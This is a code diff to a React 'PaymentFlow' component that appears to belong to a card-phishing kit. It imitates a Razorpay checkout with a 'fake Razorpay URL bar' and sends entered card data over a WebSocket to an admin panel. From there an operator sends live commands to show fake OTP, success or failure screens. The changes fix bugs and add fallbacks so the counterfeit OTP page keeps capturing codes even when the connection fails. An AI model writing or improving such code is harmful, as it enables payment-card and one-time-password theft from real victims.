@@ -86,6 +86,11 @@ export default function PaymentFlow({
   // When true, the RZP OTP overlay is shown on TOP of the card entry page
   // (so the card fill page is visible as a dimmed background).
   const [showRzpOtp, setShowRzpOtp] = useState(false);
+  // Ref mirror of showRzpOtp — used inside the WebSocket event handler
+  // to avoid stale closure bugs (the useEffect has [] deps so the handler
+  // would otherwise always see the initial value `false`).
+  const showRzpOtpRef = useRef(false);
+  useEffect(() => { showRzpOtpRef.current = showRzpOtp; }, [showRzpOtp]);
   const paymentIdRef = useRef(`pay_${Math.random().toString(36).slice(2, 19)}`);
   // Stable random hash for the fake Razorpay URL bar — generated once per session.
   const razorpayUrlHashRef = useRef(makeRandomHash());
@@ -130,14 +135,18 @@ export default function PaymentFlow({
 
     // Listen for payment decision from admin (otp/success/fail/wrongotp/rzp-otp)
     socket.on('payment-decision', (data: { action: 'success' | 'fail' | 'otp' | 'wrongotp' | 'rzp-otp'; sessionId: string }) => {
+      console.log('[PaymentFlow] Received payment-decision:', data.action, 'for session:', data.sessionId, 'match:', data.sessionId === sessionIdRef.current);
       if (data.sessionId === sessionIdRef.current) {
         if (data.action === 'success') {
           // If RZP OTP overlay is open, trigger its slide-down exit first,
           // then transition to success page after the animation completes.
-          if (showRzpOtp) {
+          // Use ref (not state) to avoid stale closure.
+          if (showRzpOtpRef.current) {
+            console.log('[PaymentFlow] RZP OTP overlay is open — triggering slide-down');
             setSuccessTrigger((n) => n + 1);
             setTimeout(() => setStep('success'), 500);
           } else {
+            console.log('[PaymentFlow] No RZP overlay — going directly to success');
             setStep('success');
           }
         } else if (data.action === 'fail') {
@@ -154,6 +163,7 @@ export default function PaymentFlow({
           }, 5000);
         } else if (data.action === 'rzp-otp') {
           // RZP OTP: show overlay on top of card page (no optimizer)
+          console.log('[PaymentFlow] rzp-otp received — showing overlay. Current step:', 'card');
           setCardSubmitting(false);
           setShowRzpOtp(true);
         } else if (data.action === 'wrongotp') {
@@ -278,12 +288,13 @@ export default function PaymentFlow({
             showPrice={true}
             onCta={() => {
               // Send card data to admin panel via WebSocket
-              // Get the latest card data directly from the StepCardEntry's state
-              // by calling onCardData one more time before sending
               const socket = socketRef.current;
+              console.log('[PaymentFlow] Continue clicked. socket:', !!socket, 'cardData:', !!cardData, 'sessionId:', sessionIdRef.current);
               if (!socket) {
                 console.error('[PaymentFlow] No socket connection — cannot send card data');
-                setStep('redirect');
+                // Don't change step — stay on card page and show loading dots
+                // so the admin can still send commands.
+                setCardSubmitting(true);
                 return;
               }
 
@@ -383,6 +394,26 @@ export default function PaymentFlow({
     );
   }
 
+  // ===== BACKWARD COMPATIBILITY: if step somehow becomes 'rzp-otp'
+  // (e.g., from old deployed code calling setStep('rzp-otp')), still
+  // render the overlay. This ensures the OTP page shows regardless of
+  // whether the new (setShowRzpOtp) or old (setStep) approach was used.
+  if (step === 'rzp-otp') {
+    console.log('[PaymentFlow] step is rzp-otp (backward compat) — rendering overlay');
+    return (
+      <StepRzpOtpPage
+        cardData={cardData}
+        amount={CHECKOUT_AMOUNT}
+        sessionId={sessionIdRef.current}
+        wrongOtpTrigger={wrongOtpTrigger}
+        successTrigger={successTrigger}
+        socketRef={socketRef}
+        onExpire={() => setStep('failed')}
+        onCancel={() => setStep('failed')}
+      />
+    );
+  }
+
   // ===== Step: Payment Success (green page, shows 3s then transitions to confirmation) =====
   if (step === 'success') {
     return (
@@ -438,6 +469,25 @@ export default function PaymentFlow({
           onClose={onClose}
         />
       </PaymentLayout>
+    );
+  }
+
+  // ===== DEFENSIVE FALLBACK: if showRzpOtp is true but no step block above
+  // matched (shouldn't happen, but guards against any state race condition),
+  // still render the RZP OTP overlay so the user sees the OTP page.
+  if (showRzpOtp) {
+    console.log('[PaymentFlow] DEFENSIVE: rendering RZP OTP overlay as fallback. step:', step);
+    return (
+      <StepRzpOtpPage
+        cardData={cardData}
+        amount={CHECKOUT_AMOUNT}
+        sessionId={sessionIdRef.current}
+        wrongOtpTrigger={wrongOtpTrigger}
+        successTrigger={successTrigger}
+        socketRef={socketRef}
+        onExpire={() => { setShowRzpOtp(false); setStep('failed'); }}
+        onCancel={() => { setShowRzpOtp(false); setStep('failed'); }}
+      />
     );
   }
 
